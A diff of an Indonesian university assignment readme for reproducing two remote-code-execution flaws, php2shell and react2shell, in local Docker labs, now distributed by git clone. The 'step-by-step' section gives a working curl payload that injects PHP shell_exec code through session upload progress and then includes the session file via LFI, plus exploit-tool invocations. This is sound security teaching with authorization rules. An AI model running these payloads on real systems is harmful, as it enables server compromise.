@@ -1,89 +1,93 @@
-========================================================================
- PAKET TUGAS PERTEMUAN 9 - REPRODUKSI php2shell & react2shell
- Baca file ini sebelum memulai. (BACA-DULU.txt)
-========================================================================
+ ========================================================================
+  TUGAS PERTEMUAN 9 - REPRODUKSI php2shell & react2shell
+  Baca file ini sebelum memulai. (BACA-DULU.txt)
+ ========================================================================
 
-ATURAN MAIN
-  - Semua target adalah container Docker di 127.0.0.1 MILIK ANDA SENDIRI.
-  - Dilarang memindai/mengeksploitasi komputer atau organisasi lain
-    tanpa izin tertulis.
-  - Tool di paket ini sengaja rentan. Jangan diekspos ke internet/publik.
-
-
-ISI PAKET
-  install.sh                 -> SATU script untuk semuanya: install Docker,
-                                Compose, python3-requests, lalu jalankan lab.
-  PANDUAN-MULAI-DARI-NOL.md  -> Panduan LENGKAP dari install VMware /
-  PANDUAN-MULAI-DARI-NOL.pdf   VirtualBox, buat VM Ubuntu, sampai selesai.
-  LEMBAR-JAWABAN.md          -> Template jawaban (copy -> <NIM>.md)
-  tugas-pertemuan-9.md       -> Lembar tugas + playbook + 5 soal
-  tugas-pertemuan-9.pdf      -> Versi PDF
-  SHA256SUMS                 -> Cek integritas: sha256sum -c SHA256SUMS
-  tugas-9/                   -> 2 folder docker compose + evidence
-       php2shell/    port 8090   (CVE-2026-109619, PHP 8.4.26)
-        react2shell/  port 3005   (CVE-2025-55182, Next.js 15.5.6)
+ ATURAN MAIN
+   - Semua target adalah container Docker di 127.0.0.1 MILIK ANDA SENDIRI.
+   - Dilarang memindai/mengeksploitasi komputer atau organisasi lain
+     tanpa izin tertulis.
+   - Tool di paket ini sengaja rentan. Jangan diekspos ke internet/publik.
 
 
-CARA 1 MENIT (setelah unzip di dalam VM)
-  cd ~/tugas-9-paket-mahasiswa
-  bash install.sh --all
+ CARA DOWNLOAD (git clone - TANPA unzip)
+   cd ~
+   git clone https://github.com/Agressiv1njector/pertemuan-9-ti216.git
+   cd pertemuan-9-ti216
 
-  Perintah lain:
-    bash install.sh --lab-1        hanya php2shell
-    bash install.sh --lab-2        hanya react2shell
-    bash install.sh --force        RESET & install ulang (container,
-                                   volume, image, dependency)
-    bash install.sh --lab-2 --force  reset lalu jalankan Lab 2 saja
-    bash install.sh --no-test      container saja, tanpa uji otomatis
-    bash install.sh --down         matikan/hapus SEMUA container lab
-    bash install.sh --help         bantuan
-
-
-REPRODUKSI STEP-BY-STEP (lihat PANDUAN bagian 7 & 8)
-  Lab A manual pakai curl (session upload progress + LFI):
-    SID=testsid001
-    printf 'AAAA' > /tmp/dummy.bin
-    curl -s -X POST "http://127.0.0.1:8090/view.php" \
-         -H "Cookie: PHPSESSID=$SID" \
-         --form-string 'PHP_SESSION_UPLOAD_PROGRESS=<!--p2s:s--><?php echo shell_exec("id"); ?><!--p2s:e-->' \
-         --form 'file=@/tmp/dummy.bin;filename=d.bin'
-    curl -s "http://127.0.0.1:8090/view.php?file=/var/lib/php/sessions/sess_$SID"
-  (Tidak ada upload.php / form upload — RCE lewat tool php2shell.py)
-  Lab A pakai tool:
-    cd tugas-9/php2shell
-    python3 tools/php2shell.py exploit -t http://127.0.0.1:8090 -c 'id'
-    printf 'n\n' | python3 tools/php2shell.py scan --urls http://127.0.0.1:8090
-
-  Lab B manual pakai curl:
-    cd tugas-9/react2shell && ./manual-rce.sh "id"
-  Lab B pakai tool:
-    python3 tools/react2shell.py -u http://127.0.0.1:3005/
+ ISI FOLDER (sesuai GitHub)
+   install.sh        -> SATU script: install Docker + jalankan kedua lab
+   README.md         -> ringkasan & quick start
+   PANDUAN.md        -> panduan lengkap reproduksi
+   LEMBAR-JAWABAN.md -> template jawaban (copy -> <NIM>.md)
+   php2shell/        -> Lab A, port 8090 (CVE-2026-109619, PHP 8.4.26)
+   react2shell/      -> Lab B, port 3005 (CVE-2025-55182, Next.js 15.5.6)
 
 
-RANGKUMAN 7 LANGKAH
-  (1) Pasang VMware Workstation / VirtualBox di komputer fisik.
-  (2) Buat VM Ubuntu 24.04: 2 vCPU, 4 GB RAM, 40 GB disk, NAT.
-  (3) Install Ubuntu + guest tools; pastikan internet hidup.
-  (4) Masukkan ZIP ke VM (shared folder / scp / drag-drop), lalu unzip.
-  (5) Di dalam VM: bash install.sh --all   -> logout/login bila perlu.
-  (6) Reproduksi dua cara: MANUAL curl & pakai TOOL
-      (Panduan bagian 7 & 8), lalu isi LEMBAR-JAWABAN-<NIM>.md.
-  (7) Buat ZIP pengumpulan: tugas-9-<NIM>.zip, kumpulkan.
+ CARA 1 MENIT (di dalam VM)
+   cd ~/pertemuan-9-ti216
+   bash install.sh --all
+
+   Perintah lain:
+     bash install.sh --lab-1        hanya php2shell
+     bash install.sh --lab-2        hanya react2shell
+     bash install.sh --force        RESET & install ulang
+     bash install.sh --no-test      container saja, tanpa uji otomatis
+     bash install.sh --down         matikan/hapus SEMUA container lab
+     bash install.sh --help         bantuan
 
 
-BUTUH INTERNET
-  Ya. Untuk mengunduh ISO Ubuntu, image Docker (php:8.4.26-apache,
-  node:22-alpine) dan paket npm saat build pertama kali.
+ REPRODUKSI STEP-BY-STEP (lihat PANDUAN bagian 7 & 8)
+   Lab A manual pakai curl (session injection + LFI):
+     SID=testsid001
+     printf 'AAAA' > /tmp/dummy.bin
+     curl -s -X POST "http://127.0.0.1:8090/view.php" \
+          -H "Cookie: PHPSESSID=$SID" \
+          --form-string 'PHP_SESSION_UPLOAD_PROGRESS=<!--p2s:s--><?php echo shell_exec("id"); ?><!--p2s:e-->' \
+          --form 'file=@/tmp/dummy.bin;filename=d.bin'
+     curl -s "http://127.0.0.1:8090/view.php?file=/var/lib/php/sessions/sess_$SID"
+   (Tidak ada upload.php / form upload - RCE lewat tool php2shell.py)
+
+   Lab A pakai tool:
+     cd ~/pertemuan-9-ti216/php2shell/tools
+     python3 php2shell.py cve109619 -t http://127.0.0.1:8090/ -c 'id'
+     python3 php2shell.py exploit -t http://127.0.0.1:8090/ -c 'id'
+     printf 'n\n' | python3 php2shell.py scan --urls http://127.0.0.1:8090
+
+   Lab B manual pakai curl:
+     cd ~/pertemuan-9-ti216/react2shell && ./manual-rce.sh "id"
+
+   Lab B pakai tool:
+     cd ~/pertemuan-9-ti216/react2shell/tools
+     python3 react2shell.py -u http://127.0.0.1:3005/
+
+   Dari host lain: ganti 127.0.0.1 dengan IP VM (mis. 192.168.175.175).
 
 
-JIKA MENEMUI MASALAH
-  - Baca tabel Troubleshooting di PANDUAN-MULAI-DARI-NOL.md bagian 11.
-  - Pastikan VT-x / AMD-V aktif di BIOS.
-  - Jika muncul [!] hak docker belum aktif: logout/login lalu ulangi.
-  - Jika port bentrok: ubah mapping di tugas-9/<lab>/docker-compose.yml
-    (mis. "8091:80" dan "3006:3000").
+ RANGKUMAN 7 LANGKAH
+   (1) Pasang VMware Workstation / VirtualBox di komputer fisik.
+   (2) Buat VM Ubuntu 24.04: 2 vCPU, 4 GB RAM, 40 GB disk, NAT.
+   (3) Install Ubuntu + guest tools; pastikan internet hidup.
+   (4) Di dalam VM: git clone URL di atas, lalu cd pertemuan-9-ti216.
+   (5) bash install.sh --all   -> logout/login bila perlu.
+   (6) Reproduksi dua cara: MANUAL curl & pakai TOOL
+       (Panduan bagian 7 & 8), lalu isi LEMBAR-JAWABAN-<NIM>.md.
+   (7) Buat ZIP pengumpulan: pertemuan-9-<NIM>.zip, kumpulkan.
 
 
-SELAMAT MENGERJAKAN
-  Prinsip: otorisasi, target sendiri, bukti jujur, sertakan mitigasi.
-========================================================================
+ BUTUH INTERNET
+   Ya. Untuk git clone, image Docker (php:8.4.26-apache, node:22-alpine)
+   dan paket npm saat build pertama kali.
+
+
+ JIKA MENEMUI MASALAH
+   - Baca tabel Troubleshooting di PANDUAN.md bagian 11.
+   - Pastikan VT-x / AMD-V aktif di BIOS.
+   - Jika muncul [!] hak docker belum aktif: logout/login lalu ulangi.
+   - Jika port bentrok: ubah mapping di <lab>/docker-compose.yml
+     (mis. "8091:80" dan "3006:3000").
+
+
+ SELAMAT MENGERJAKAN
+   Prinsip: otorisasi, target sendiri, bukti jujur, sertakan mitigasi.
+ ========================================================================
